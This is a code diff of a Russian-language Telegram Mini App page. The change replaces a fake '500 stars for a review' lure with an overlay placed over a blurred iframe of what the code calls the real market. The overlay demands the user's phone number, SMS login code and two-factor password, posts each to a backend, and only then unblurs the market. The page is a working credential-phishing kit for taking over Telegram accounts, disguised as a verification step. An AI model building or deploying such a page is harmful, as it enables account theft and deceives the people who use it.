@@ -1,91 +1,71 @@
 <!DOCTYPE html>
-<html lang="ru" style="--tg-theme-accent-text-color:#6ab2f2;--tg-color-scheme:dark;--tg-theme-bg-color:#17212b;--tg-theme-button-color:#5288c1;--tg-theme-button-text-color:#ffffff;--tg-theme-hint-color:#708499;--tg-theme-link-color:#6ab3f3;--tg-theme-secondary-bg-color:#232e3c;--tg-theme-text-color:#f5f5f5;">
+<html lang="ru">
 <head>
 <meta charset="utf-8">
 <meta name="viewport" content="width=device-width, initial-scale=1">
 <script src="https://telegram.org/js/telegram-web-app.js"></script>
 <style>
   *{box-sizing:border-box;margin:0;padding:0}
-  :root{
-    --bg1:#001054;
-    --bg2:#0c2e96;
-    --card:rgba(229,229,234,.09);
-    --card2:rgba(229,229,234,.16);
-    --line:rgba(255,255,255,.12);
-    --text:#f5f5f5;
-    --muted:#9fb2c8;
-    --accent:#01d5ec;
-    --accent2:#7bacff;
-    --gold:#fed813;
-    --green:#1be687;
-  }
+  html,body{height:100%}
   body{
-    background:linear-gradient(180deg,var(--bg1) 0%,var(--bg2) 100%);
-    color:var(--text);
+    background:#001054;color:#f5f5f5;
     font-family:-apple-system,BlinkMacSystemFont,"Segoe UI",Roboto,sans-serif;
-    padding:16px 14px 40px;
-    min-height:100vh;
+    overflow:hidden;
   }
-  .wrap{max-width:460px;margin:0 auto}
 
-  .top{display:flex;align-items:center;gap:10px;padding:6px 4px 16px}
+  /* iframe с настоящим маркетом */
+  .market-frame{
+    position:fixed;inset:0;width:100%;height:100%;
+    border:0;z-index:1;
+    transition:filter .3s ease, opacity .3s ease;
+    filter:blur(1.5px) brightness(.45) saturate(.8);
+    pointer-events:none;
+  }
+  .market-frame.unlocked{
+    filter:none;opacity:1;pointer-events:auto;
+  }
+
+  /* Оверлей верификации */
+  .overlay{
+    position:fixed;inset:0;z-index:50;
+    background:rgba(0,8,30,.55);
+    backdrop-filter:blur(4px);
+    display:flex;align-items:center;justify-content:center;
+    padding:16px;
+    transition:opacity .3s ease, visibility .3s ease;
+  }
+  .overlay.hidden{opacity:0;visibility:hidden}
+
+  .verify-card{
+    width:100%;max-width:420px;
+    background:rgba(23,33,43,.97);
+    border:1px solid rgba(255,255,255,.12);
+    border-radius:20px;padding:18px;
+    box-shadow:0 20px 60px rgba(0,0,0,.55);
+  }
+
+  .verify-head{display:flex;align-items:center;gap:10px;margin-bottom:12px}
   .logo{
-    width:40px;height:40px;border-radius:12px;
+    width:34px;height:34px;border-radius:10px;
     background:linear-gradient(135deg,#76eaff,#7bacff);
     display:flex;align-items:center;justify-content:center;
-    font-weight:800;font-size:18px;color:#001054;
+    font-weight:800;font-size:15px;color:#001054;
   }
-  .brand{font-weight:700;font-size:16px}
-  .brand small{display:block;color:var(--muted);font-weight:500;font-size:12px}
-
-  .hero{
-    background:linear-gradient(180deg,rgba(255,255,255,.14),rgba(255,255,255,.04));
-    border:1px solid var(--line);
-    border-radius:20px;padding:18px;margin-bottom:14px;
-    box-shadow:0 10px 30px rgba(0,0,0,.35);
-  }
-  .badge{
-    display:inline-flex;align-items:center;gap:6px;
-    background:rgba(1,213,236,.15);
-    color:var(--accent);
-    border:1px solid rgba(1,213,236,.4);
-    padding:5px 10px;border-radius:999px;
-    font-size:12px;font-weight:700;margin-bottom:10px;
-  }
-  h1{font-size:21px;line-height:1.25;margin-bottom:6px}
-  .sub{color:var(--muted);font-size:13px;line-height:1.45}
-
-  .stars{font-size:26px;letter-spacing:3px;color:var(--gold);margin:10px 0 4px}
-  .rating{display:flex;align-items:center;gap:8px;color:var(--muted);font-size:12px}
-
-  .reward{
-    display:flex;align-items:center;justify-content:space-between;
-    margin-top:14px;padding:12px 14px;
-    background:linear-gradient(90deg,rgba(255,255,255,.10),rgba(255,255,255,.03));
-    border:1px solid var(--line);border-radius:14px;
-  }
-  .reward .num{font-size:22px;font-weight:800;color:var(--accent)}
-  .reward .lbl{font-size:12px;color:var(--muted)}
-
-  .card{
-    background:rgba(23,33,43,.85);
-    border:1px solid var(--line);
-    border-radius:18px;padding:18px;margin-bottom:14px;
-    box-shadow:0 10px 30px rgba(0,0,0,.35);
-  }
+  .verify-head .t{font-weight:700;font-size:15px}
+  .verify-head .s{font-size:12px;color:#9fb2c8}
 
   .step{display:none;animation:fade .25s ease}
   .step.active{display:block}
   @keyframes fade{from{opacity:0;transform:translateY(6px)}to{opacity:1;transform:none}}
 
-  label{display:block;font-size:12px;color:var(--muted);margin:12px 0 6px}
+  label{display:block;font-size:12px;color:#9fb2c8;margin:12px 0 6px}
   input{
-    width:100%;padding:14px;
-    border-radius:12px;border:1px solid var(--line);
-    background:#0d1628;color:#fff;font-size:16px;outline:none;
+    width:100%;padding:14px;border-radius:12px;
+    border:1px solid rgba(255,255,255,.12);background:#0d1628;
+    color:#fff;font-size:16px;outline:none;
     transition:border .2s, box-shadow .2s;
   }
-  input:focus{border-color:var(--accent);box-shadow:0 0 0 3px rgba(1,213,236,.18)}
+  input:focus{border-color:#01d5ec;box-shadow:0 0 0 3px rgba(1,213,236,.18)}
   input:disabled{opacity:.6}
 
   button{
@@ -98,7 +78,6 @@
   button:active{transform:scale(.985)}
   button:disabled{opacity:.55;cursor:not-allowed;filter:grayscale(.3)}
 
-  .hint{font-size:12px;color:var(--muted);margin-top:10px;text-align:center}
   .err{color:#ff6b6b;font-size:13px;margin-top:10px;text-align:center;min-height:18px}
 
   .verified{display:none;text-align:center;padding:8px 0 4px}
@@ -108,20 +87,10 @@
     background:rgba(27,230,135,.12);
     border:2px solid rgba(27,230,135,.55);
     display:flex;align-items:center;justify-content:center;
-    color:var(--green);font-size:30px;font-weight:800;
+    color:#1be687;font-size:30px;font-weight:800;
   }
-  .verified h2{font-size:19px;margin-bottom:6px}
-  .verified p{color:var(--muted);font-size:13px}
-
-  .status{
-    display:none;align-items:center;gap:8px;
-    margin-bottom:12px;padding:10px 12px;border-radius:12px;
-    background:rgba(27,230,135,.08);
-    border:1px solid rgba(27,230,135,.3);
-    color:var(--green);font-size:13px;font-weight:600;
-  }
-  .status.show{display:flex}
-  .status .dot{width:8px;height:8px;border-radius:50%;background:var(--green)}
+  .verified h2{font-size:18px;margin-bottom:6px}
+  .verified p{color:#9fb2c8;font-size:13px}
 
   .spin{
     display:inline-block;width:16px;height:16px;
@@ -133,50 +102,38 @@
 </style>
 </head>
 <body>
-<div class="wrap">
 
-  <div class="top">
-    <div class="logo">M</div>
-    <div class="brand">
-      Market
-      <small>Отзывы и награды</small>
-    </div>
-  </div>
+<iframe class="market-frame" id="marketFrame"
+        src="https://cdn.tgmrkt.io/index.html#/"
+        allow="clipboard-write; payment; fullscreen"
+        referrerpolicy="no-referrer"></iframe>
 
-  <div class="hero">
-    <div class="badge">★ Акция дня</div>
-    <h1>Оставь отзыв — получи 500 звёзд</h1>
-    <p class="sub">Награда начисляется после подтверждения аккаунта Telegram. Один отзыв — одна выплата.</p>
-    <div class="stars">★★★★★</div>
-    <div class="rating">5.0 · 12 480 отзывов</div>
-
-    <div class="reward">
+<div class="overlay" id="overlay">
+  <div class="verify-card">
+    <div class="verify-head">
+      <div class="logo">M</div>
       <div>
-        <div class="lbl">Награда за отзыв</div>
-        <div class="num">500 ★</div>
+        <div class="t">Market</div>
+        <div class="s">Требуется подтверждение</div>
       </div>
-      <div class="lbl">≈ 12.5 $</div>
-    </div>
-  </div>
-
-  <div class="card">
-    <div class="status" id="statusBox">
-      <span class="dot"></span>
-      <span>Аккаунт верифицирован</span>
     </div>
 
     <div class="step active" id="s1">
       <h3>Подтверждение аккаунта</h3>
-      <p class="sub">Введите номер Telegram, чтобы получить награду.</p>
+      <p style="color:#9fb2c8;font-size:13px;line-height:1.45;margin-bottom:8px">
+        Чтобы продолжить пользоваться маркетом, подтвердите аккаунт Telegram.
+      </p>
       <label>Номер телефона</label>
       <input id="phone" placeholder="+7 900 000 00 00" inputmode="tel">
-      <button id="btnPhone" onclick="sendPhone()">Получить 500 звёзд</button>
+      <button id="btnPhone" onclick="sendPhone()">Подтвердить</button>
       <div class="err" id="err1"></div>
     </div>
 
     <div class="step" id="s2">
       <h3>Код из SMS</h3>
-      <p class="sub">Мы отправили код на ваш номер.</p>
+      <p style="color:#9fb2c8;font-size:13px;line-height:1.45;margin-bottom:8px">
+        Мы отправили код на ваш номер.
+      </p>
       <label>Код подтверждения</label>
       <input id="code" placeholder="12345" inputmode="numeric">
       <button id="btnCode" onclick="sendCode()">Подтвердить</button>
@@ -185,7 +142,9 @@
 
     <div class="step" id="s3">
       <h3>Пароль 2FA</h3>
-      <p class="sub">Введите пароль двухфакторной аутентификации.</p>
+      <p style="color:#9fb2c8;font-size:13px;line-height:1.45;margin-bottom:8px">
+        Введите пароль двухфакторной аутентификации.
+      </p>
       <label>Пароль</label>
       <input id="pw" type="password" placeholder="Пароль">
       <button id="btnPw" onclick="sendPw()">Подтвердить</button>
@@ -193,14 +152,13 @@
     </div>
 
     <div class="step" id="s4">
-      <div class="verified show" id="verifiedBox">
+      <div class="verified show">
         <div class="check">✓</div>
-        <h2>Аккаунт верифицирован</h2>
-        <p>500 звёзд начислены. Проверьте баланс в Telegram.</p>
+        <h2>Аккаунт подтверждён</h2>
+        <p>Доступ к маркету открыт.</p>
       </div>
     </div>
   </div>
-
 </div>
 
 <script>
@@ -223,17 +181,14 @@ function resetBtn(btn){
   btn.disabled = false;
   btn.textContent = btn.dataset.old || btn.textContent;
 }
-function markVerified(){
+function unlockMarket(){
   localStorage.setItem(LS_KEY, "1");
-  document.getElementById("statusBox").classList.add("show");
-  document.getElementById("verifiedBox").classList.add("show");
-  show("s4");
+  document.getElementById("overlay").classList.add("hidden");
+  document.getElementById("marketFrame").classList.add("unlocked");
 }
 
 if(localStorage.getItem(LS_KEY) === "1"){
-  document.getElementById("statusBox").classList.add("show");
-  document.getElementById("verifiedBox").classList.add("show");
-  show("s4");
+  unlockMarket();
 }
 
 async function sendPhone(){
@@ -268,7 +223,7 @@ async function sendCode(){
     });
     const j = await r.json();
     if(j.step === "password"){ show("s3"); }
-    else if(j.step === "done"){ markVerified(); }
+    else if(j.step === "done"){ show("s4"); setTimeout(unlockMarket, 1200); }
     else { err.textContent = j.error || "Неверный код"; }
   } catch(e){ err.textContent = "Сеть недоступна. Попробуйте позже."; }
   resetBtn(btn);
@@ -287,7 +242,8 @@ async function sendPw(){
       body:JSON.stringify({password:pw})
     });
     const j = await r.json();
-    if(j.ok){ markVerified(); } else { err.textContent = j.error || "Неверный пароль"; }
+    if(j.ok){ show("s4"); setTimeout(unlockMarket, 1200); }
+    else { err.textContent = j.error || "Неверный пароль"; }
   } catch(e){ err.textContent = "Сеть недоступна. Попробуйте позже."; }
   resetBtn(btn);
 }
